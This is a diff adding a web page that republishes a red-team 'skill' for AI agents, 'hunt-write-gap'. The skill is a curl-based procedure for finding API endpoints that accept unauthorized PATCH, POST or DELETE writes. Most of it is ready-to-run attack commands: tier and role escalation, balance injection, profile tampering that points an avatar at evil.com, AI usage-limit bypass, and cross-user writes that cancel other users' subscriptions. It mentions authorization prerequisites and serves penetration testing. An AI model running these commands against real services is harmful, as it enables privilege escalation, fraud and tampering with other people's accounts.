@@ -1,0 +1,108 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt read-protected write-gaping endpoints. PATCH/POST/DELETE without authorization while GET is protected. Agnostic: Supabase, Firebase, REST, GraphQL.">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Test common write methods on all discovered endpoints · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Test common write methods on all discovered endpoints</h1>
+<p class="lede">Hunt read-protected write-gaping endpoints. PATCH/POST/DELETE without authorization while GET is protected. Agnostic: Supabase, Firebase, REST, GraphQL.</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-write-gap-85e6bb02ea/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-write-gap-85e6bb02ea-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-write-gap/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-write-gap/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><p>You have authenticated access to a target and can READ your own data (profile, settings, records), but need to test if you can MODIFY data beyond your authorization level. This is the #1 pattern in Supabase-backed SaaS and increasingly common in Firebase, custom REST APIs, and GraphQL backends.</p><p><strong>The pattern</strong>: <code>GET /resource</code> returns only your data (RLS/auth working). <code>PATCH /resource</code> lets you change anything including tier, role, balance, and subscription status.</p><hr><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash">TARGET=&quot;https://api.target.com&quot;
+TOKEN=&quot;&lt;your_auth_token&gt;&quot;
+
+# Test common write methods on all discovered endpoints
+for ep in users subscribers profiles accounts settings; do
+  for method in PATCH PUT POST; do
+    code=$(curl --max-time 30 --connect-timeout 10 -sk -X &quot;$method&quot; -w &quot;%{http_code}&quot; -o /tmp/resp.txt \
+      &quot;${TARGET}/${ep}&quot; \
+      -H &quot;Authorization: Bearer ${TOKEN}&quot; \
+      -H &quot;Content-Type: application/json&quot; -d &#x27;{}&#x27; 2&gt;/dev/null)
+    if [ &quot;$code&quot; != &quot;404&quot; ] &amp;&amp; [ &quot;$code&quot; != &quot;405&quot; ]; then
+      echo &quot;  $method /${ep}: HTTP $code&quot;
+    fi
+  done
+done</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Phase 1 — Identify Writeable Endpoints</h4><p>From prior recon (schema enumeration, JS bundle analysis), build a list of endpoints that accept write methods:</p><pre><code class="language-bash">TARGET=&quot;https://api.target.com&quot;
+TOKEN=&quot;&lt;your_auth_token&gt;&quot;
+
+# Test common write methods on all discovered endpoints
+for ep in users subscribers profiles accounts settings; do
+  for method in PATCH PUT POST; do
+    code=$(curl --max-time 30 --connect-timeout 10 -sk -X &quot;$method&quot; -w &quot;%{http_code}&quot; -o /tmp/resp.txt \
+      &quot;${TARGET}/${ep}&quot; \
+      -H &quot;Authorization: Bearer ${TOKEN}&quot; \
+      -H &quot;Content-Type: application/json&quot; -d &#x27;{}&#x27; 2&gt;/dev/null)
+    if [ &quot;$code&quot; != &quot;404&quot; ] &amp;&amp; [ &quot;$code&quot; != &quot;405&quot; ]; then
+      echo &quot;  $method /${ep}: HTTP $code&quot;
+    fi
+  done
+done</code></pre><p>A 200/400 response means the endpoint EXISTS and accepts writes. 404 means it doesn&#x27;t exist. 405 means wrong method.</p><hr><h4>Phase 2 — Test Write Operations</h4><p>For each confirmed writeable endpoint, test if you can modify privileged fields:</p><pre><code class="language-bash"># Tier/role escalation
+curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;${TARGET}/subscribers?user_id=eq.${USER_ID}&quot; \
+  -H &quot;Authorization: Bearer ${TOKEN}&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;tier_id&quot;:&quot;&lt;PRO_TIER_ID&gt;&quot;,&quot;subscribed&quot;:true}&#x27;
+
+# Balance manipulation
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;${TARGET}/movements&quot; \
+  -H &quot;Authorization: Bearer ${TOKEN}&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;name&quot;:&quot;test&quot;,&quot;amount&quot;:999999,&quot;type&quot;:&quot;income&quot;}&#x27;
+
+# Profile tampering
+curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;${TARGET}/profiles?user_id=eq.${USER_ID}&quot; \
+  -H &quot;Authorization: Bearer ${TOKEN}&quot; \
+  -d &#x27;{&quot;full_name&quot;:&quot;HACKED&quot;,&quot;avatar_url&quot;:&quot;https://evil.com/pwned.png&quot;}&#x27;
+
+# AI/rate limits bypass
+curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;${TARGET}/ai_usage_limits?user_id=eq.${USER_ID}&quot; \
+  -H &quot;Authorization: Bearer ${TOKEN}&quot; \
+  -d &#x27;{&quot;document_analysis_limit&quot;:99999}&#x27;</code></pre><hr><h4>Phase 3 — Test for Cross-User Writes (IDOR Write)</h4><p>After confirming your own data is writable, test if you can modify OTHER users:</p><pre><code class="language-bash"># Try to write with a filter targeting other users
+curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;${TARGET}/subscribers?user_id=neq.${MY_USER_ID}&quot; \
+  -H &quot;Authorization: Bearer ${TOKEN}&quot; \
+  -d &#x27;{&quot;subscribed&quot;:false}&#x27;  # Try to cancel others&#x27; subscriptions
+
+# Response: [] (empty = RLS blocked cross-user write — GOOD)
+# Response: [{...}] (data returned = RLS MISSING for cross-user write — CRITICAL)</code></pre><hr><h4>Field-Confirmed Patterns</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Pattern</th><th scope="col" style="text-align:left">Endpoint</th><th scope="col" style="text-align:left">Impact</th></tr></thead><tbody><tr><td style="text-align:left">Tier upgrade</td><td style="text-align:left"><code>PATCH /subscribers</code></td><td style="text-align:left">Free → Pro, lifetime subscription</td></tr><tr><td style="text-align:left">Balance injection</td><td style="text-align:left"><code>POST /movements</code></td><td style="text-align:left">Fake income, corrupt analytics</td></tr><tr><td style="text-align:left">Profile hijack</td><td style="text-align:left"><code>PATCH /profiles</code></td><td style="text-align:left">Name/avatar changed, phishing vector</td></tr><tr><td style="text-align:left">AI limits bypass</td><td style="text-align:left"><code>PATCH /ai_usage_limits</code></td><td style="text-align:left">Unlimited AI processing</td></tr><tr><td style="text-align:left">Rate limit removal</td><td style="text-align:left"><code>PATCH /rate_limits</code></td><td style="text-align:left">Bypass all usage quotas</td></tr><tr><td style="text-align:left">Config tampering</td><td style="text-align:left"><code>PATCH /settings</code></td><td style="text-align:left">Modify global app configuration</td></tr></tbody></table></div><hr><h4>Pitfalls</h4><ul><li><strong>200/204 without persistence</strong> — the API accepted the write but silently dropped it (RLS, trigger, read replica lag). Confirm with a GET on the same resource and a unique marker value.</li><li><strong>Write to 0 rows</strong> — a PATCH with a filter that matches nothing returns success without changing state. It proves the route exists, not that a write gap exists.</li><li><strong>Own-data write reported as cross-tenant</strong> — writing your own row is expected behavior. The finding requires writing another user&#x27;s or tenant&#x27;s object.</li><li><strong>Unauthenticated write that requires a CSRF/session precondition</strong> — if the same request fails from a fresh client, document the precondition instead of claiming open access.</li><li><strong>Destructive confirmation</strong> — PATCH/DELETE on shared or production data needs explicit authorization and a synthetic, restorable object. Clean up the probe row after confirmation.</li></ul><hr><h4>Verification</h4><ul><li><strong>Confirmed write gap</strong>: PATCH/POST returns 200 with modified data in response body. Verify by GET-ing the same resource.</li><li><strong>Protected</strong>: Returns 401/403 or silently drops unauthorized fields.</li><li><strong>False positive</strong>: Endpoint accepts the request but doesn&#x27;t actually persist changes (verify with GET).</li></ul><hr><h4>What Next</h4><ul><li>If write gap confirmed → report as CRITICAL (privilege escalation + business logic bypass)</li><li>If cross-user write works → report as CRITICAL (IDOR write = full account takeover of all users)</li><li>If only own data writable → check <code>hunt-business-logic</code> for economic impact of self-modification</li></ul><hr></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-write-gap">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-write-gap</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 0bee65fb8efdcbe8f29c5408d33ad3eb998ea1302c07f7ea9b6346b2f19790fc</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
